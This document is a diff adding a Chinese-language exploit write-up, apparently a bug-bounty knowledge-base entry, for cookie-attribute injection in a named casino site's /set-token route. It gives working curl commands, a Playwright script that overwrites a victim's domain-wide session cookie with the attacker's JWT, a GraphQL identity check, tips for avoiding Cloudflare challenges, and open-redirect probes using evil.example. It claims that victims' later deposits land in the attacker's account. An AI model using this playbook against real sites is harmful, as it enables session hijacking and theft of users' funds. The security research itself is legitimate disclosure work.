@@ -1,0 +1,80 @@
+# bitcasino 白标 /set-token 路由 Cookie 属性注入 → 单链会话固定 / 登录 CSRF
+
+## 一句话
+`GET /set-token/<lang path>?token=<值>` 把 query 参数原样拼进 `Set-Cookie`（不鉴权、不校验 JWT、不编码），
+传 `token=<JWT>;Domain=.<父域>` 即可注入 Domain 属性，覆盖受害者已登录的域级 token。
+受害者仅需打开一条链接，落地页与后续重载都以攻击者账号运行。
+
+## 前置条件
+1. 攻击者持任意有效 JWT：同站 GraphQL 匿名 `userManagementRegisterAsUser` 自助注册即发 30 天 JWT（无 captcha、无邮箱验证，见 KB 507）。
+2. 受害者只需访问链接；已登录时其 `.<父域>` 域 token 被同名/同域/同路径替换。
+3. URL 中必须是**原始分号** `;Domain=...`；写成 `%3B` 会作为普通字符留在 cookie 值里，属性不生效。
+4. 同源码白标站（bitcasino.io / bitcasino9.io 等同家族）共用该路由，判定阶段优先用无 Cloudflare 挑战的姊妹站。
+
+## Step 0 —— 静态判据（1 个请求，30 秒）
+```bash
+# 注入成功的样子
+curl -s -D - -o /dev/null \
+  'https://<SIBLING_HOST>/set-token/zh?token=ABC;Domain=.<SIBLING_DOMAIN>'
+# 期望
+# HTTP/2 302
+# location: https://<SIBLING_HOST>/zh
+# set-cookie: token=ABC;Domain=.<SIBLING_DOMAIN>; Path=/
+```
+
+三个对照必须一起跑，缺一会误判：
+```bash
+curl -s -D - -o /dev/null 'https://<HOST>/set-token/zh?token=ABC123'   # → token=ABC123; Path=/（服务端不追加属性）
+curl -s -D - -o /dev/null 'https://<HOST>/set-token/zh'                # → token=; Path=/（纯拼接）
+curl -s -D - -o /dev/null 'https://<HOST>/set-token/zh?token=ABC%3BDomain%3D.x'
+#                                           → 值原样保留 ABC%3BDomain%3D.x（拼接而非解码后过滤）
+```
+
+## Step 1 —— 覆盖受害者的域级 cookie（真实浏览器）
+```python
+# Playwright 要点；<PARENT_DOMAIN> 形如 .bitcasino.io
+ctx = browser.new_context()
+ctx.add_cookies([{
+    "name": "token", "value": "<VICTIM_B_JWT>",
+    "domain": "<PARENT_DOMAIN>", "path": "/",
+    "httpOnly": False, "sameSite": "Lax",
+}])
+attacker_url = f"https://<HOST>/set-token/zh?token=<ATTACKER_JWT>;Domain=<PARENT_DOMAIN>"
+page = ctx.new_page()
+page.goto(attacker_url)
+page.wait_for_url("**/zh")
+# 判据：jar 里同名同域只剩一条，且值 = ATTACKER_JWT
+print(ctx.cookies())   # [('.bitcasino.io', '<ATTACKER_JWT>')]
+```
+持久性判据：**连续 2 次重载 + 等待 120–180 秒**，jar 与身份字段必须恒定，否则不算成立。
+
+响应侧应看到：
+```
+HTTP/2 302
+location: https://<HOST>/zh
+set-cookie: token=<ATTACKER_JWT>;Domain=<PARENT_DOMAIN>; Path=/
+```
+
+## Step 2 —— 身份回读（唯一有效判据）
+```http
+POST /graphql HTTP/2
+Host: <HOST>
+Authorization: Bearer <ATTACKER_JWT>
+Content-Type: application/json
+
+{"query":"query{userManagement{currentUser{id username email}}}"}
+```
+```json
+200 {"data":{"userManagement":{"currentUser":{"username":"<ATTACKER_TEST_USER>","userId":"VXNlck1hbmFnZW1lbnRVc2VyOkZ4cGlNaUhYZ0g5RXB5SkJY", "email":"<REDACTED>"}}}}
+```
+只回 200 不算数，必须比对 `currentUser` 身份字段。
+
+## 边界 / 失败原因
+- **不带 `;Domain=` 只写 host-only cookie**：干净访客能被登录为攻击者，但已登录受害者（`.父域` 的 token=B 存在）会保持 B —— `/zh` 的 SSR 返回 `token=; Path=/; Max-Age=0` 删掉 host-only 同名副本。这是本路线与旧 postMessage 路线的关键差别，别省略 Domain。
+- **无开放重定向**：`//evil.example`、`https://evil.example`、`%2f%2f`、`@`、`../` 全部归一到同主机；302 的 Location 丢弃 token 参数、保留其他参数。不要在这个面继续投入。
+- **次要影响**：垃圾 token 覆盖 host-only 会话后 `/zh` 回 401 → 跳登录并清 cookie，即“一条链接强制登出”。
+- **旁支泄露面（非利用前提）**：若 token 确实留在页面 URL 上（`/zh?token=...`），页面会把完整 URL 发给第三方 webchat 配置接口（url 参数）与 Orbit 采集（PageView body）。官方 302 会丢 token，故正常流程命中为 0。
+- 对主站走平台代理可能被 Cloudflare 挑战；静态判定阶段优先用同源码姊妹站，或 `--noproxy '*'` 直连。
+
+## 资金归属（沿用已验证机理，非本次新验证）
+服务端按请求携带的 Bearer 判定入账归属；因此受害者后续在收银台的入金/游戏行为会落入攻击者账户（见 finding#8237 的实测结论）。
